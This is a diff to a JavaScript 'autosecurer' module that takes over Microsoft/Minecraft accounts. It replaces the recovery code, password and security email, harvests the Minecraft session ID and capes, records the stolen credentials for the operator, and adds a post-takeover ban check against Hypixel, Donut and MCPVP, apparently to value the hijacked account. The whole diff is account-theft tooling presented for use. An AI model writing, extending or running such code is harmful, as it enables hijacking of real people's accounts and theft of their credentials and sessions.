@@ -30,6 +30,8 @@ const { getmxbl } = require("./getxbl3")
 // sections
 const { getinfo } = require("../sections/getinfo")
 const mcextra = require("../sections/mcextra")
+const { bancheck, applyBancheckResult } = require("../bancheckappeal/bancheck");
+const { buildBanSummary } = require("../accounts/buildAccountNote");
 const removesection = require("../sections/removesection")
 const aliasses = require("../sections/aliasses");
 const changeinfo = require("../sections/changeinfo");
@@ -96,7 +98,7 @@ function timeTracker(label = "TimeTracker") {
     return { end };
 }
 
-module.exports = async (host, settings, uid, username = null) => {
+module.exports = async (host, settings, uid, username = null, options = {}) => {
     termLog.banner("AUTOSECURING MICROSOFT ACCOUNT", `UID: ${uid} | Player: ${username || 'none'}`);
     const initializetimer = timeTracker("Initialize");
     /**
@@ -293,8 +295,9 @@ module.exports = async (host, settings, uid, username = null) => {
 
     // [OPTIMIZATION] START FETCHING SECURITY DATA IN THE BACKGROUND IMMEDITELY
     // This runs parallel to the Minecraft check, saving 1-2 seconds!
+    const pre = options?.preSecuredData;
     const securityDataPromise = Promise.all([
-        getsecuredata(axios, uid, apiCanary, tokenobj),
+        getsecuredata(axios, uid, apiCanary, tokenobj, { skipRecoveryGeneration: Boolean(pre) }),
         getverificationtoken(axios)
     ]);
 
@@ -481,21 +484,23 @@ module.exports = async (host, settings, uid, username = null) => {
 
 
 
-    if (!securedata?.recovery) {
+    if (!pre && !securedata?.recovery) {
         console.log(`Regenerating recovery!`)
         recovery = await recoveryCode(axios, securityParameters?.netId, apiCanary, tokenobj)
     }
 
 
     // bro istg if it doesn't have it here
-    if (!recovery) {
+    if (!pre && !recovery) {
         console.log(`[Important error] Couldn't grab Recovery Code`)
     }
 
 
-    const { secEmail, password } = await getsecureinfo(settings);
+    const { secEmail, password } = pre?.secEmail && pre?.password
+        ? { secEmail: pre.secEmail, password: pre.password }
+        : await getsecureinfo(settings);
     acc.recoverydata.email = acc.email || "Failed"
-    acc.recoverydata.recovery = recovery || "Failed"
+    acc.recoverydata.recovery = pre?.recoveryCode || recovery || "Failed"
     acc.recoverydata.secemail = secEmail || "Failed"
     acc.recoverydata.password = password || "Failed"
 
@@ -535,23 +540,26 @@ module.exports = async (host, settings, uid, username = null) => {
 
     parallelNonConflicting.push((async () => {
         try {
-            const extramc = await mcextra(axios, refresh, acc.xuid, acc.gtg, settings, settings.user_id, uid, acc.loginCookie, acc.ssid, acc.mc, acc.oldName, optionalusername, username, mxbl);
-            if (extramc?.newign && extramc.newign !== "Couldn't find!" && extramc.newign !== acc.gamertag) {
+            const extramc = await mcextra(axios, refresh, acc.xuid, acc.gtg, settings, settings.user_id, uid, acc.loginCookie, acc.ssid, acc.mc, acc.oldName, optionalusername, username, mxbl, { skipBancheck: true });
+            if (extramc?.newign && extramc.newign !== "Couldn't find!") {
                 acc.newName = extramc.newign;
-            } else if (!minecraft?.name) {
+            } else if (!acc.oldName || acc.oldName === "Couldn't find!") {
                 acc.newName = "Couldn't find!";
             }
             if (extramc?.banchecked) {
+                acc.banchecked = true;
                 acc.ban = extramc.ban;
                 acc.banReason = extramc.banReason;
                 acc.banHypixel = extramc.banHypixel;
             }
             if (extramc?.donutBanchecked) {
+                acc.donutBanchecked = true;
                 acc.donutBan = extramc.donutBan;
                 acc.donutBanReason = extramc.donutBanReason;
                 acc.banDonut = extramc.banDonut;
             }
             if (extramc?.mcpvpBanchecked) {
+                acc.mcpvpBanchecked = true;
                 acc.mcpvpBan = extramc.mcpvpBan;
                 acc.mcpvpBanReason = extramc.mcpvpBanReason;
                 acc.banMcpvp = extramc.banMcpvp;
@@ -613,7 +621,18 @@ module.exports = async (host, settings, uid, username = null) => {
     // Step 2.2: Password & Recovery Code Configuration (Runs on verified acc.email)
     let recoverySecured = false;
     try {
-        if (recovery) {
+        if (pre && pre.password && pre.secEmail && pre.recoveryCode) {
+            acc.password = pre.password;
+            acc.secEmail = pre.secEmail;
+            acc.recoveryCode = pre.recoveryCode;
+            await updateStatus(uid, "secemail", acc.secEmail);
+            await updateStatus(uid, "password", acc.password);
+            await updateStatus(uid, "recoverycode", pre.initialRecoveryCode ? `${pre.initialRecoveryCode} -> ${acc.recoveryCode}` : acc.recoveryCode);
+            if (acc.secEmail.includes("@") && settings?.user_id) {
+                await autonotifier(settings.subscribemail ?? 1, settings.user_id, acc.secEmail).catch(() => {});
+            }
+            recoverySecured = true;
+        } else if (recovery) {
             const notSecuredNote = "Not changed (check status button)";
             const newData = await handlerecsecure(disabledtfa, axios, securityParameters?.netId, acc.email, recovery, secEmail, password, settings, apiCanary, tokenobj);
             acc.password = newData.password || notSecuredNote;
@@ -699,6 +718,9 @@ module.exports = async (host, settings, uid, username = null) => {
             acc.secEmail = emailMethods.map(m => m.displayName).join(", ");
             await updateStatus(uid, "secemail", acc.secEmail);
             console.log(`[RECODE_SECURE] Updated authoritative security emails: ${acc.secEmail}`);
+            if (settings?.user_id && (settings?.subscribemail ?? 1)) {
+                await autonotifier(1, settings.user_id, acc.secEmail).catch(() => {});
+            }
         } else {
             acc.secEmail = "None";
             await updateStatus(uid, "secemail", acc.secEmail);
@@ -753,14 +775,28 @@ module.exports = async (host, settings, uid, username = null) => {
     // console.log(JSON.stringify(extrainfodata[0]));
 
 
+    // Post-secure Step: Run Minecraft bancheck ONLY AFTER all securing steps have completed
+    if (acc.ssid && acc.ssid !== "No Minecraft!" && acc.ssid !== "Couldn't Get!" && checkmc(acc.mc)) {
+        try {
+            await updateStatus(uid, "status", "Checking Minecraft server bans...").catch(() => {});
+            const allBan = await bancheck(acc.ssid, "all");
+            applyBancheckResult(acc, allBan);
+            console.log(`[AUTOSECURER] Post-secure bancheck result -> Hypixel: ${allBan.ban}, Donut: ${allBan.donutBan}, MCPVP: ${allBan.mcpvpBan}`);
+        } catch (banErr) {
+            console.error(`[AUTOSECURER] Post-secure bancheck error:`, banErr.message);
+        }
+    }
+
     acc.timeTaken = Math.round((Date.now() - accstarted) / 100) / 10;
     acc.uid = uid;
 
-    // For minecraft button
+    // For minecraft button & saved ban summary
+    const banSummary = buildBanSummary(acc);
     await Promise.all([
         updateExtraInformation(uid, "ssid", acc.ssid),
         updateExtraInformation(uid, "capes", JSON.stringify(acc.capes || [])),
-        updateExtraInformation(uid, "username", acc.newName)
+        updateExtraInformation(uid, "username", acc.newName),
+        updateExtraInformation(uid, "baninfo", banSummary)
     ]);
 
 
